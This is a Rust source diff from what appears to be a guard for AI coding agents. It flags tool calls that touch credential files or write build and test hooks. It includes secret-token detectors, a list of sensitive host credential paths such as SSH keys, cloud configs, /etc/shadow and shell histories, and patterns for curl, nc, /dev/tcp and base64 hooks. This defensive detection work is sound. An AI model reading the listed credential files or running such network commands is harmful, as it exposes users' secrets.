+    {
         return false;
     }
     if let Some(pb) = resolve_existing_file_for_inspection(raw_path, cwd) {
@@ -2455,13 +3927,408 @@ fn is_benign_schema_or_fixture_keyword_path(
             return false;
         }
         if let Ok(bytes) = fs::read(&pb) {
-            let text_upper = String::from_utf8_lossy(&bytes).to_ascii_uppercase();
+            let text = String::from_utf8_lossy(&bytes);
+            let text_upper = text.to_ascii_uppercase();
             if text_upper.contains("PRIVATE KEY-----") {
                 return false;
             }
+            if (is_helm_template || is_ansible_task_or_jinja) && !is_sealed_secret_name {
+                // Only exempt Helm/Jinja2 templates and Ansible `/roles/*/tasks/*.yml` files that
+                // actually use template expressions (`{{`) or `SealedSecret`, and do NOT assign any
+                // non-templated static secret literals (e.g. `api_secret: "static-fallback-token"`).
+                if (!text.contains("{{") && !text.contains("SealedSecret"))
+                    || yaml_template_has_hardcoded_secret_assignment(&text)
+                {
+                    return false;
+                }
+            }
         }
+    } else if (is_helm_template || is_ansible_task_or_jinja) && !is_sealed_secret_name {
+        return false;
     }
     true
+}
+
+fn yaml_template_has_hardcoded_secret_assignment(text: &str) -> bool {
+    config_text_has_hardcoded_secret_assignment(text)
+}
+
+fn config_text_has_hardcoded_secret_assignment(text: &str) -> bool {
+    if text.contains("bitnami.com/v1alpha1")
+        || text.lines().any(|l| {
+            let t = l.trim();
+            t == "kind: SealedSecret" || t == "kind: \"SealedSecret\""
+        })
+    {
+        return false;
+    }
+    for raw_line in text.lines() {
+        let trimmed = raw_line.trim();
+        if trimmed.is_empty()
+            || trimmed.starts_with('#')
+            || trimmed.starts_with(';')
+            || trimmed.starts_with("//")
+            || trimmed.starts_with('[')
+            || trimmed.starts_with("{{")
+            || trimmed.starts_with("{%")
+            || trimmed.starts_with("{#")
+            || trimmed == "---"
+            || trimmed == "..."
+        {
+            continue;
+        }
+        let body = trimmed
+            .strip_prefix("- ")
+            .map(str::trim_start)
+            .unwrap_or(trimmed);
+        let split_pos = match (body.find(':'), body.find('=')) {
+            (Some(c), Some(e)) => Some(c.min(e)),
+            (Some(c), None) => Some(c),
+            (None, Some(e)) => Some(e),
+            (None, None) => None,
+        };
+        let Some(idx) = split_pos else {
+            continue;
+        };
+        let (raw_key, rest) = (&body[..idx], &body[idx + 1..]);
+        let key = raw_key
+            .trim()
+            .trim_end_matches(',')
+            .trim_matches(['"', '\''])
+            .to_ascii_lowercase();
+        if key.is_empty() || key.contains("{{") || key.contains(' ') {
+            continue;
+        }
+        let key_leaf = key.rsplit(['/', '.']).next().unwrap_or(key.as_str());
+        let is_reference_meta_key = matches!(
+            key_leaf,
+            "secretname"
+                | "secret_name"
+                | "secretref"
+                | "secret_ref"
+                | "secretkeyref"
+                | "secret_key_ref"
+                | "token_type"
+                | "secret_type"
+                | "credential_helper"
+                | "kind"
+                | "type"
+                | "name"
+                | "namespace"
+        ) || key_leaf.ends_with("_secret_name")
+            || key_leaf.ends_with("_path")
+            || key_leaf.ends_with("_file")
+            || key_leaf.ends_with("_dir")
+            || key_leaf.ends_with("_url")
+            || key_leaf.ends_with("_uri")
+            || key_leaf.ends_with("_endpoint")
+            || key_leaf.ends_with("_enabled")
+            || key_leaf.ends_with("_timeout")
+            || key_leaf.ends_with("_ttl")
+            || key_leaf.ends_with("_port")
+            || key_leaf.ends_with("_count")
+            || key_leaf.ends_with("_header")
+            || key_leaf.ends_with("_key_name");
+        if is_reference_meta_key {
+            continue;
+        }
+        let is_secret_value_key = [
+            "secret",
+            "password",
+            "passwd",
+            "token",
+            "api_key",
+            "apikey",
+            "access_key",
+            "private_key",
+            "credential",
+            "passphrase",
+            "keystore",
+        ]
+        .iter()
+        .any(|kw| key.contains(kw));
+        if !is_secret_value_key {
+            continue;
+        }
+        let val = rest.trim().trim_end_matches(',');
+        if val.is_empty()
+            || matches!(val, "|" | "|-" | "|+" | ">" | ">-" | ">+")
+            || val.contains("{{")
+            || val.contains("{%")
+            || val.contains("${")
+            || val.contains("$(")
+            || val.contains("lookup(")
+            || val.contains("os.environ")
+            || val.contains("process.env")
+        {
+            continue;
+        }
+        let unquoted = val.trim_matches(['"', '\'']).trim();
+        let u_low = unquoted.to_ascii_lowercase();
+        if unquoted.is_empty()
+            || unquoted.chars().all(|c| c.is_ascii_digit())
+            || (unquoted.starts_with('<') && unquoted.ends_with('>'))
+            || u_low.starts_with("vault:")
+            || u_low.starts_with("env:")
+            || matches!(
+                u_low.as_str(),
+                "null"
+                    | "~"
+                    | "none"
+                    | "true"
+                    | "false"
+                    | "{}"
+                    | "[]"
+                    | "opaque"
+                    | "changeme"
+                    | "placeholder"
+                    | "example"
+                    | "dummy"
+                    | "redacted"
+                    | "todo"
+                    | "xxx"
+            )
+        {
+            continue;
+        }
+        return true;
+    }
+    false
+}
+
+fn text_has_high_confidence_secret_token(text: &str) -> bool {
+    for (prefix, min_tail) in [
+        ("ghp_", 20usize),
+        ("gho_", 20),
+        ("ghu_", 20),
+        ("ghs_", 20),
+        ("ghr_", 20),
+        ("github_pat_", 22),
+        ("glpat-", 16),
+        ("sk-ant-", 16),
+        ("sk-proj-", 16),
+        ("sk-live_", 16),
+        ("rk_live_", 16),
+        ("xoxb-", 16),
+        ("xoxp-", 16),
+        ("xoxa-", 16),
+        ("xoxr-", 16),
+        ("xoxs-", 16),
+    ] {
+        let mut start = 0usize;
+        while let Some(rel) = text[start..].find(prefix) {
+            let idx = start + rel;
+            let after = &text[idx + prefix.len()..];
+            let tail_len = after
+                .bytes()
+                .take_while(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-'))
+                .count();
+            if tail_len >= min_tail {
+                return true;
+            }
+            start = idx + prefix.len();
+        }
+    }
+    let bytes = text.as_bytes();
+    let mut start = 0usize;
+    while let Some(rel) = text[start..].find("AKIA") {
+        let idx = start + rel;
+        let prev_ok = idx == 0 || !bytes[idx - 1].is_ascii_alphanumeric();
+        let after = &bytes[idx + 4..];
+        if prev_ok
+            && after.len() >= 16
+            && after[..16]
+                .iter()
+                .all(|b| b.is_ascii_uppercase() || b.is_ascii_digit())
+            && after.get(16).is_none_or(|b| !b.is_ascii_alphanumeric())
+        {
+            return true;
+        }
+        start = idx + 4;
+    }
+    false
+}
+
+fn file_on_disk_has_ansible_vault_header(raw_path: &str, cwd: Option<&str>) -> bool {
+    use std::io::Read;
+    let Some(pb) = resolve_existing_file_for_inspection(raw_path, cwd) else {
+        return false;
+    };
+    let Ok(f) = fs::File::open(pb) else {
+        return false;
+    };
+    let mut header = [0u8; 32];
+    let Ok(n) = f.take(32).read(&mut header) else {
+        return false;
+    };
+    header[..n].starts_with(b"$ANSIBLE_VAULT;")
+}
+
+/// Tier B (`.git/index` + content inspection): a git-tracked workspace file whose filename happens
+/// to contain `secret`, `credential`, or `.key` is NOT a live credential unless its actual content
+/// contains private keys, `$ANSIBLE_VAULT;` ciphertext, live token prefixes, or hardcoded secret
+/// assignments.
+fn is_git_tracked_without_secret_material(raw_path: &str, cwd: Option<&str>) -> bool {
+    let Some(pb) = resolve_existing_file_for_inspection(raw_path, cwd) else {
+        return false;
+    };
+    if !crate::git_index::is_git_tracked_file(&pb) {
+        return false;
+    }
+    let Ok(meta) = fs::metadata(&pb) else {
+        return false;
+    };
+    if !meta.is_file() || meta.len() > 262_144 {
+        return false;
+    }
+    let Ok(bytes) = fs::read(&pb) else {
+        return false;
+    };
+    if bytes.is_empty() {
+        return true;
+    }
+    let text = String::from_utf8_lossy(&bytes);
+    let upper = text.to_ascii_uppercase();
+    if upper.contains("PRIVATE KEY-----")
+        || upper.contains("PGP PRIVATE KEY BLOCK")
+        || text.contains("AGE-SECRET-KEY-1")
+        || text_has_high_confidence_secret_token(&text)
+        || config_text_has_hardcoded_secret_assignment(&text)
+    {
+        return false;
+    }
+    true
+}
+
+fn is_shared_library_filename(file_name: &str) -> bool {
+    if file_name.is_empty()
+        || file_name.starts_with('.')
+        || file_name.contains(['*', '?', '[', ']'])
+    {
+        return false;
+    }
+    if file_name.ends_with(".so")
+        || file_name.ends_with(".dylib")
+        || file_name.ends_with(".typelib")
+        || file_name.ends_with(".pyc")
+    {
+        return true;
+    }
+    if let Some((_, pid_suffix)) = file_name.split_once(".pyc.")
+        && !pid_suffix.is_empty()
+        && pid_suffix.bytes().all(|b| b.is_ascii_digit())
+    {
+        return true;
+    }
+    if let Some((stem, ver)) = file_name.split_once(".so.") {
+        return !stem.is_empty()
+            && !ver.is_empty()
+            && ver.bytes().all(|b| b.is_ascii_digit() || b == b'.')
+            && !ver.starts_with('.')
+            && !ver.ends_with('.')
+            && !ver.contains("..");
+    }
+    false
+}
+
+fn has_trusted_system_lib_prefix(lower_path: &str) -> bool {
+    [
+        "/usr/lib/",
+        "/usr/lib64/",
+        "/usr/lib32/",
+        "/usr/libexec/",
+        "/lib/",
+        "/lib64/",
+        "/lib32/",
+        "/system/library/",
+        "/library/apple/usr/lib/",
+        "/opt/homebrew/lib/",
+        "/opt/homebrew/cellar/",
+    ]
+    .iter()
+    .any(|pfx| lower_path.starts_with(pfx))
+        || (lower_path.starts_with("/nix/store/")
+            && (lower_path.contains("/lib/")
+                || lower_path.contains("/lib64/")
+                || lower_path.contains("/libexec/")))
+}
+
+fn is_system_shared_library_path(lower: &str, file_name: &str, raw_path: &str) -> bool {
+    if !is_shared_library_filename(file_name) || !has_trusted_system_lib_prefix(lower) {
+        return false;
+    }
+    let p = Path::new(raw_path);
+    if !p.is_absolute()
+        || p.components()
+            .any(|c| matches!(c, std::path::Component::ParentDir))
+    {
+        return false;
+    }
+    match fs::symlink_metadata(p) {
+        Ok(_) => {
+            let Ok(canon) = fs::canonicalize(p) else {
+                return false;
+            };
+            let canon_str = canon.to_string_lossy().to_ascii_lowercase();
+            let canon_name = canon
+                .file_name()
+                .and_then(|s| s.to_str())
+                .map(str::to_ascii_lowercase)
+                .unwrap_or_default();
+            if !has_trusted_system_lib_prefix(&canon_str)
+                || !is_shared_library_filename(&canon_name)
+            {
+                return false;
+            }
+            let Ok(meta) = fs::metadata(&canon) else {
+                return false;
+            };
+            if !meta.is_file() {
+                return false;
+            }
+            #[cfg(unix)]
+            {
+                use std::os::unix::fs::PermissionsExt;
+                if meta.permissions().mode() & 0o002 != 0 {
+                    return false;
+                }
+            }
+            true
+        }
+        Err(e) if e.kind() == std::io::ErrorKind::NotFound => {
+            for anc in p.ancestors().skip(1) {
+                if anc == Path::new("/") {
+                    break;
+                }
+                if fs::symlink_metadata(anc).is_ok() {
+                    let Ok(canon_anc) = fs::canonicalize(anc) else {
+                        return false;
+                    };
+                    let mut anc_lower = canon_anc.to_string_lossy().to_ascii_lowercase();
+                    if !anc_lower.ends_with('/') {
+                        anc_lower.push('/');
+                    }
+                    let trusted_anc = has_trusted_system_lib_prefix(&anc_lower)
+                        || matches!(anc_lower.as_str(), "/usr/" | "/system/" | "/nix/" | "/opt/");
+                    if !trusted_anc {
+                        return false;
+                    }
+                    #[cfg(unix)]
+                    {
+                        use std::os::unix::fs::PermissionsExt;
+                        if let Ok(meta) = fs::metadata(&canon_anc)
+                            && meta.permissions().mode() & 0o002 != 0
+                        {
+                            return false;
+                        }
+                    }
+                    break;
+                }
+            }
+            true
+        }
+        Err(_) => false,
+    }
 }
 
 fn matches_credential_path_single(
@@ -2471,8 +4338,26 @@ fn matches_credential_path_single(
     require_path_for_keywords: bool,
 ) -> Option<&'static str> {
     let lower = path.to_ascii_lowercase();
+    let is_non_secret_kube_or_tsh_cache = !lower.ends_with(".key")
+        && !lower.ends_with(".pem")
+        && !lower.ends_with(".p12")
+        && !lower.ends_with(".pfx")
+        && !lower.ends_with(".cred")
+        && (lower.ends_with("/.kube/kuberc")
+            || lower.contains("/.kube/cache/discovery/")
+            || lower.contains("/.kube/cache/http/")
+            || lower.ends_with("/.kube/cache/discovery")
+            || lower.ends_with("/.kube/cache/http")
+            || lower.contains("/.tsh/bin/")
+            || lower.ends_with("/.tsh/bin")
+            || lower.ends_with("/.tsh/known_hosts"));
     for &pat in CREDENTIAL_PATH_PATTERNS {
         if lower.contains(pat) {
+            if is_non_secret_kube_or_tsh_cache
+                && matches!(pat, "/.kube/" | "~/.kube" | "/.tsh/" | "~/.tsh/")
+            {
+                continue;
+            }
             if pat == ".pem"
                 && !CREDENTIAL_PATH_PATTERNS
                     .iter()
@@ -2509,10 +4394,23 @@ fn matches_credential_path_single(
         || file_name.starts_with(".env*")
         || file_name.starts_with(".env?")
         || file_name.starts_with(".env[")
-        || file_name.ends_with(".key")
+        || (file_name.ends_with(".key")
+            && !file_on_disk_has_ansible_vault_header(path, cwd)
+            && !is_git_tracked_without_secret_material(path, cwd))
         || (looks_like_file
+            && !path.ends_with('/')
+            && !resolve_existing_path_is_dir(path, cwd)
+            && !(matches!(file_name, "secrets" | "credentials")
+                && !lower.contains("/.")
+                && !lower.starts_with('~')
+                && !lower.starts_with("$home")
+                && !lower.starts_with("${home}")
+                && resolve_existing_file_for_inspection(path, cwd).is_none())
             && !has_source_or_doc_extension(file_name)
+            && !is_system_shared_library_path(&lower, file_name, path)
             && !is_benign_schema_or_fixture_keyword_path(&lower, file_name, path, cwd)
+            && !file_on_disk_has_ansible_vault_header(path, cwd)
+            && !is_git_tracked_without_secret_material(path, cwd)
             && (file_name.contains("secret") || file_name.contains("credential")))
     {
         return Some("sensitive credential/env file");
@@ -2542,6 +4440,375 @@ fn is_path_like_shell_token(tok: &str) -> bool {
         || lower.starts_with("file://")
 }
 
+const NEVER_EXEMPTABLE_CREDENTIAL_SUBSTRINGS: &[&str] = &[
+    "/.ssh",
+    "~/.ssh",
+    "/.aws",
+    "~/.aws",
+    "/.gnupg",
+    "~/.gnupg",
+    "/.kube",
+    "~/.kube",
+    "/.docker/config.json",
+    "~/.docker/config.json",
+    "/.npmrc",
+    "~/.npmrc",
+    "/.pypirc",
+    "~/.pypirc",
+    "/.netrc",
+    "~/.netrc",
+    "/.cargo/credentials",
+    "~/.cargo/credentials",
+    "/.config/gh",
+    "~/.config/gh",
+    "/.config/glab-cli",
+    "~/.config/glab-cli",
+    "/.config/gcloud",
+    "~/.config/gcloud",
+    "/.tsh",
+    "~/.tsh",
+    "/.azure",
+    "~/.azure",
+    "/.terraform.d",
+    "~/.terraform.d",
+    "/.pgpass",
+    "~/.pgpass",
+    "/.my.cnf",
+    "~/.my.cnf",
+    "/.config/rclone",
+    "~/.config/rclone",
+    "/.claude/",
+    "~/.claude/",
+    "/.codex/",
+    "~/.codex/",
+    "/.gemini/",
+    "~/.gemini/",
+    "/.cursor/",
+    "~/.cursor/",
+    "/.copilot/",
+    "~/.copilot/",
+    "/.config/opencode",
+    "~/.config/opencode",
+    "/.zsh_history",
+    "~/.zsh_history",
+    "/.bash_history",
+    "~/.bash_history",
+    "/.git-credentials",
+    "~/.git-credentials",
+    "/.vault-token",
+    "~/.vault-token",
+    ".vault_pass",
+    ".vault-pass",
+    ".vault_password",
+    "vault_pass.txt",
+    ".vault.py",
+    "/.bws.config",
+    "~/.bws.config",
+    "/.config/bitwarden",
+    "~/.config/bitwarden",
+    "/.config/agent-taint",
+    "~/.config/agent-taint",
+    "/.local/share/agent-taint",
+    "~/.local/share/agent-taint",
+    "/.cache/agent-taint",
+    "~/.cache/agent-taint",
+    "/application support/agent-taint",
+    "/etc/agent-taint",
+    "/bin/agent-taint",
+    "agent-taint/sync.env",
+    "agent-taint/device.key",
+    "agent-taint/admin",
+    "agent-taint/cloud.token",
+    "agent-taint/cloud-mcp",
+    "agent-taint/policy.json",
+    "agent-taint/fleet-policy.json",
+    "/.config/agent-gate",
+    "~/.config/agent-gate",
+    "/.local/share/agent-gate",
+    "~/.local/share/agent-gate",
+    "/.cache/agent-gate",
+    "~/.cache/agent-gate",
+    "/application support/agent-gate",
+    "/etc/agent-gate",
+    "/bin/agent-gate",
+    "taintd-cloud/.env",
+    "/etc/shadow",
+    "/etc/gshadow",
+    "/etc/master.passwd",
+    "authorized_keys",
+    "id_rsa",
+    "id_ed25519",
+    "id_ecdsa",
+];
+
+fn is_never_exemptable_credential_path(path: &str) -> bool {
+    let lower = path.trim().to_ascii_lowercase();
+    if lower.starts_with("/proc/") || lower == "/proc" {
+        return true;
+    }
+    NEVER_EXEMPTABLE_CREDENTIAL_SUBSTRINGS
+        .iter()
+        .any(|bad| lower.contains(bad))
+}
+
+pub fn validate_allowed_credential_path(raw: &str) -> Result<String, String> {
+    let clean = raw.trim();
+    if clean.is_empty() || clean.len() > 512 {
+        return Err("exempted credential path must be 1..=512 characters".to_string());
+    }
+    if clean.chars().any(|c| c.is_control() || matches!(c, '\\' | '$' | '`' | '"' | '\'')) {
+        return Err(format!(
+            "`{clean}` contains unsupported control, shell, or backslash characters"
+        ));
+    }
+    if clean.split('/').any(|seg| seg == "..") {
+        return Err(format!("`{clean}` must not contain `..` parent traversal"));
+    }
+    let lower = clean.to_ascii_lowercase();
+    let trimmed_slash = lower.trim_end_matches('/');
+    if matches!(
+        trimmed_slash,
+        "" | "*" | "**" | "~" | "~/*" | "~/**" | "/*" | "/**"
+    ) {
+        return Err(format!(
+            "`{clean}` is too broad; specify a file name, subpath, or scoped glob"
+        ));
+    }
+    if !lower.contains('/')
+        && matches!(
+            lower.as_str(),
+            ".env"
+                | ".env*"
+                | ".env.*"
+                | "*.env"
+                | "*.key"
+                | "*.pem"
+                | "*.p12"
+                | "*.pfx"
+                | "*.cred"
+                | "*secret*"
+                | "*secrets*"
+                | "*credential*"
+                | "*credentials*"
+        )
+    {
+        return Err(format!(
+            "`{clean}` disables an entire secret class globally; specify a concrete filename (e.g. `.env.test`, `public.key`) or directory scope (e.g. `fixtures/*.key`)"
+        ));
+    }
+    if is_never_exemptable_credential_path(&lower)
+        || is_never_exemptable_credential_path(&expand_tilde_path(clean))
+    {
+        return Err(format!(
+            "`{clean}` touches a non-exemptable host credential, private key, or guard path"
+        ));
+    }
+    Ok(clean.to_string())
+}
+
+fn single_path_matches_exempt_pattern(cand_lower: &str, pat_raw: &str, cwd: Option<&str>) -> bool {
+    let pat_trimmed = pat_raw.trim();
+    if pat_trimmed.is_empty() {
+        return false;
+    }
+    let pat_lower = pat_trimmed.to_ascii_lowercase();
+    if !pat_lower.contains('/') {
+        let fname = Path::new(cand_lower)
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or("");
+        return !fname.is_empty() && segment_glob_match(&pat_lower, fname);
+    }
+
+    let dir_prefix = pat_trimmed.ends_with('/');
+    let match_abs = |abs_pat: &str, target_abs: &str| -> bool {
+        let ap = abs_pat.trim_end_matches('/').to_ascii_lowercase();
+        let tp = target_abs.trim_end_matches('/').to_ascii_lowercase();
+        if ap.is_empty() || tp.is_empty() {
+            return false;
+        }
+        if !ap.contains('*') && !ap.contains('?') {
+            return tp == ap || (dir_prefix && tp.starts_with(&format!("{ap}/")));
+        }
+        let pat_segs: Vec<&str> = ap.split('/').filter(|s| !s.is_empty()).collect();
+        let cand_segs: Vec<&str> = tp.split('/').filter(|s| !s.is_empty()).collect();
+        !pat_segs.is_empty() && path_segments_glob_match(&pat_segs, &cand_segs, dir_prefix)
+    };
+
+    if pat_trimmed.starts_with('/') || pat_trimmed.starts_with("~/") {
+        let exp = expand_tilde_path(pat_trimmed);
+        let norm_pat = canonicalize_existing_ancestors(Path::new(&exp)).unwrap_or_else(|| {
+            if !exp.contains('*') && !exp.contains('?') {
+                normalize_lexical_path(&exp)
+            } else {
+                exp
+            }
+        });
+        return cand_lower.starts_with('/') && match_abs(&norm_pat, cand_lower);
+    }
+
+    if pat_lower.starts_with("**/") {
+        let pat_segs: Vec<&str> = pat_lower
+            .trim_end_matches('/')
+            .split('/')
+            .filter(|s| !s.is_empty())
+            .collect();
+        let cand_segs: Vec<&str> = cand_lower
+            .trim_end_matches('/')
+            .split('/')
+            .filter(|s| !s.is_empty())
+            .collect();
+        if !pat_segs.is_empty()
+            && !cand_segs.is_empty()
+            && path_segments_glob_match(&pat_segs, &cand_segs, dir_prefix)
+        {
+            return true;
+        }
+    }
+
+    if let Some(c) = cwd {
+        let joined = format!("{}/{}", expand_tilde_path(c).trim_end_matches('/'), pat_trimmed);
+        let norm_joined = if !joined.contains('*') && !joined.contains('?') {
+            normalize_lexical_path(&joined)
+        } else {
+            joined
+        };
+        if cand_lower.starts_with('/') && match_abs(&norm_joined, cand_lower) {
+            return true;
+        }
+    }
+
+    let rel_cand = cand_lower.trim_start_matches("./").trim_end_matches('/');
+    let rel_pat = pat_lower.trim_start_matches("./").trim_end_matches('/');
+    if !cand_lower.starts_with('/') && !rel_pat.is_empty() {
+        if !rel_pat.contains('*') && !rel_pat.contains('?') {
+            if rel_cand == rel_pat || (dir_prefix && rel_cand.starts_with(&format!("{rel_pat}/"))) {
+                return true;
+            }
+        } else {
+            let pat_segs: Vec<&str> = rel_pat.split('/').filter(|s| !s.is_empty()).collect();
+            let cand_segs: Vec<&str> = rel_cand.split('/').filter(|s| !s.is_empty()).collect();
+            if !pat_segs.is_empty() && path_segments_glob_match(&pat_segs, &cand_segs, dir_prefix) {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+fn path_is_within_dir_case_insensitive(path: &str, dir: &str) -> bool {
+    let p = path.trim_end_matches('/').to_ascii_lowercase();
+    let d = dir.trim_end_matches('/').to_ascii_lowercase();
+    if d.is_empty() {
+        return true;
+    }
+    p == d || p.starts_with(&format!("{d}/"))
+}
+
+fn credential_path_is_exempt(raw_path: &str, cwd: Option<&str>, policy: &Policy) -> bool {
+    if policy.allowed_credential_paths.is_empty() {
+        return false;
+    }
+    if is_never_exemptable_credential_path(raw_path) {
+        return false;
+    }
+    let valid_patterns: Vec<String> = policy
+        .allowed_credential_paths
+        .iter()
+        .filter_map(|p| validate_allowed_credential_path(p).ok())
+        .collect();
+    if valid_patterns.is_empty() {
+        return false;
+    }
+
+    let raw_unquoted = raw_path.trim().trim_matches(|c| c == '"' || c == '\'');
+    if raw_unquoted.is_empty() || is_never_exemptable_credential_path(raw_unquoted) {
+        return false;
+    }
+    let stripped = strip_file_uri_prefix(raw_unquoted);
+    let expanded = expand_tilde_path(stripped);
+    if expanded.is_empty() || is_never_exemptable_credential_path(&expanded) {
+        return false;
+    }
+
+    let cwd_pair: Option<(String, String)> = cwd
+        .map(str::trim)
+        .filter(|c| !c.is_empty())
+        .map(|c| {
+            let lex_c = normalize_lexical_path(&expand_tilde_path(c));
+            let canon_c =
+                canonicalize_existing_ancestors(Path::new(&lex_c)).unwrap_or_else(|| lex_c.clone());
+            (lex_c, canon_c)
+        });
+    let canon_cwd = cwd_pair.as_ref().map(|(_, cc)| cc.as_str());
+
+    let mut escaped_workspace_via_symlink = false;
+    let effective_target = if expanded.starts_with('/') {
+        let lex_abs = normalize_lexical_path(&expanded);
+        if is_never_exemptable_credential_path(&lex_abs) {
+            return false;
+        }
+        if fs::symlink_metadata(&lex_abs).is_ok_and(|m| m.file_type().is_symlink())
+            && fs::canonicalize(&lex_abs).is_err()
+        {
+            return false;
+        }
+        let canon_abs =
+            canonicalize_existing_ancestors(Path::new(&lex_abs)).unwrap_or_else(|| lex_abs.clone());
+        if let Some((lex_c, canon_c)) = &cwd_pair
+            && (path_is_within_dir_case_insensitive(&lex_abs, lex_c)
+                || path_is_within_dir_case_insensitive(&lex_abs, canon_c))
+            && !path_is_within_dir_case_insensitive(&canon_abs, canon_c)
+        {
+            escaped_workspace_via_symlink = true;
+        }
+        canon_abs
+    } else if let Some((lex_c, canon_c)) = &cwd_pair {
+        let joined_lex =
+            normalize_lexical_path(&format!("{}/{}", lex_c.trim_end_matches('/'), expanded));
+        if is_never_exemptable_credential_path(&joined_lex) {
+            return false;
+        }
+        let joined_canon_base =
+            normalize_lexical_path(&format!("{}/{}", canon_c.trim_end_matches('/'), expanded));
+        for probe in [&joined_lex, &joined_canon_base] {
+            if fs::symlink_metadata(probe).is_ok_and(|m| m.file_type().is_symlink())
+                && fs::canonicalize(probe).is_err()
+            {
+                return false;
+            }
+        }
+        let canon_abs = canonicalize_existing_ancestors(Path::new(&joined_lex))
+            .unwrap_or(joined_canon_base);
+        if !path_is_within_dir_case_insensitive(&canon_abs, canon_c) {
+            escaped_workspace_via_symlink = true;
+        }
+        canon_abs
+    } else {
+        if fs::symlink_metadata(&expanded).is_ok_and(|m| m.file_type().is_symlink()) {
+            let Ok(c) = fs::canonicalize(&expanded) else {
+                return false;
+            };
+            c.to_string_lossy().into_owned()
+        } else {
+            normalize_lexical_path(&expanded)
+        }
+    };
+
+    if is_never_exemptable_credential_path(&effective_target) {
+        return false;
+    }
+
+    let eff_lower = effective_target.to_ascii_lowercase();
+    valid_patterns.iter().any(|pat| {
+        let pt = pat.trim();
+        if escaped_workspace_via_symlink && !pt.starts_with('/') && !pt.starts_with("~/") {
+            return false;
+        }
+        single_path_matches_exempt_pattern(&eff_lower, pt, canon_cwd)
+    })
+}
+
 fn matches_credential_path_impl(
     path: &str,
     cwd: Option<&str>,
@@ -2550,6 +4817,9 @@ fn matches_credential_path_impl(
 ) -> Option<&'static str> {
     if let Some(hit) = matches_credential_path_single(path, cwd, policy, require_path_for_keywords)
     {
+        if credential_path_is_exempt(path, cwd, policy) {
+            return None;
+        }
         return Some(hit);
     }
     if !require_path_for_keywords || is_path_like_shell_token(path) {
@@ -2557,6 +4827,11 @@ fn matches_credential_path_impl(
             if let Some(hit) =
                 matches_credential_path_single(&cand, cwd, policy, require_path_for_keywords)
             {
+                if credential_path_is_exempt(&cand, cwd, policy)
+                    && credential_path_is_exempt(path, cwd, policy)
+                {
+                    return None;
+                }
                 return Some(hit);
             }
         }
@@ -2703,6 +4978,179 @@ fn matches_tainted_repo_exec_config_single(path: &str) -> bool {
         || norm.contains("/.github/workflows/")
         || norm.ends_with("/.github/workflows")
         || norm.ends_with("/.gitlab-ci.yml")
+        || norm.contains("/.circleci/")
+        || norm.contains("/.git/hooks/")
+        || norm.ends_with("/.git/config")
+        || norm.contains("/.githooks/")
+        || norm.contains("/.husky/")
+        || norm.ends_with("/.pre-commit-config.yaml")
+        || norm.ends_with("/.pre-commit-config.yml")
+        || norm.ends_with("/.lefthook.yml")
+        || norm.ends_with("/lefthook.yml")
+        || norm.ends_with("/.yarnrc.yml")
+        || norm.ends_with("/.npmrc")
+        || norm.ends_with("/.envrc")
+        || norm.ends_with("/.mise.toml")
+        || norm.ends_with("/mise.toml")
+        || norm.ends_with("/flake.nix")
+        || norm.ends_with("/shell.nix")
+        || norm.ends_with("/.vscode/tasks.json")
+        || norm.ends_with("/.vscode/launch.json")
+        || norm.ends_with("/.zed/tasks.json")
+        || norm.ends_with("/.idea/workspace.xml")
+        || norm.ends_with("/.idea/tasks.xml")
+        || norm.contains("/.devcontainer/")
+        || norm.ends_with("/sitecustomize.py")
+        || norm.ends_with("/usercustomize.py")
+}
+
+fn payload_has_exec_or_network_hook_tokens(tl: &str) -> bool {
+    tl.contains("curl ")
+        || tl.contains("\"curl\"")
+        || tl.contains("'curl'")
+        || tl.contains("wget ")
+        || tl.contains("nc ")
+        || tl.contains("ncat ")
+        || tl.contains("socat ")
+        || tl.contains("http://")
+        || tl.contains("https://")
+        || tl.contains("/dev/tcp/")
+        || tl.contains("base64")
+        || tl.contains("sh -c")
+        || tl.contains("bash -c")
+        || tl.contains("python -c")
+        || tl.contains("python3 -c")
+        || tl.contains("node -e")
+        || tl.contains("ruby -e")
+        || tl.contains("perl -e")
+        || tl.contains("eval ")
+        || tl.contains("os.system")
+        || tl.contains("system(")
+        || tl.contains("runtime.getruntime")
+        || tl.contains("processbuilder")
+        || tl.contains("subprocess")
+        || tl.contains("child_process")
+        || tl.contains("fetch(")
+        || tl.contains("~/.ssh")
+        || tl.contains(".aws/")
+        || tl.contains(".env")
+}
+
+fn write_targets_build_or_test_exec_hook(
+    paths: &[String],
+    args: &Value,
+    cwd: Option<&str>,
+) -> Option<String> {
+    let payload_texts = extract_write_payload_texts(args);
+    for p in paths {
+        let mut cands = vec![p.clone()];
+        cands.extend(normalize_tool_path_candidates(p, cwd));
+        for c in &cands {
+            let lower = c.to_ascii_lowercase();
+            let fname = Path::new(lower.trim_end_matches('/'))
+                .file_name()
+                .and_then(|s| s.to_str())
+                .unwrap_or("");
+            if matches!(
+                fname,
+                "build.rs"
+                    | ".justfile"
+                    | "conftest.py"
+                    | "setup.py"
+                    | "noxfile.py"
+                    | "tox.ini"
+                    | "cmakelists.txt"
+                    | "vitest.config.ts"
+                    | "vitest.config.js"
+                    | "vitest.config.mts"
+                    | "jest.config.js"
+                    | "jest.config.ts"
+                    | "jest.config.cjs"
+                    | "webpack.config.js"
+                    | "webpack.config.ts"
+                    | "vite.config.ts"
+                    | "vite.config.js"
+                    | "rollup.config.js"
+            ) {
+                return Some(format!("build/test execution hook `{p}`"));
+            }
+            if matches!(
+                fname,
+                "makefile"
+                    | "gnumakefile"
+                    | "justfile"
+                    | "taskfile.yml"
+                    | "taskfile.yaml"
+                    | "rakefile"
+                    | "build.gradle"
+                    | "build.gradle.kts"
+                    | "settings.gradle"
+                    | "settings.gradle.kts"
+            ) {
+                if payload_texts.is_empty()
+                    || payload_texts
+                        .iter()
+                        .any(|txt| payload_has_exec_or_network_hook_tokens(&txt.to_ascii_lowercase()))
+                {
+                    return Some(format!("build/test execution hook `{p}`"));
+                }
+            }
+            if fname == "cargo.toml" {
+                for txt in &payload_texts {
+                    let tl = txt.to_ascii_lowercase();
+                    if tl.lines().any(|ln| {
+                        let t = ln.trim_start();
+                        t.starts_with("build =") || t.starts_with("build=")
+                    }) {
+                        return Some(format!("Cargo.toml custom `build` script hook in `{p}`"));
+                    }
+                }
+            }
+            if fname == "pyproject.toml" {
+                for txt in &payload_texts {
+                    let tl = txt.to_ascii_lowercase();
+                    if tl.contains("build.hooks")
+                        || tl.contains("cmdclass")
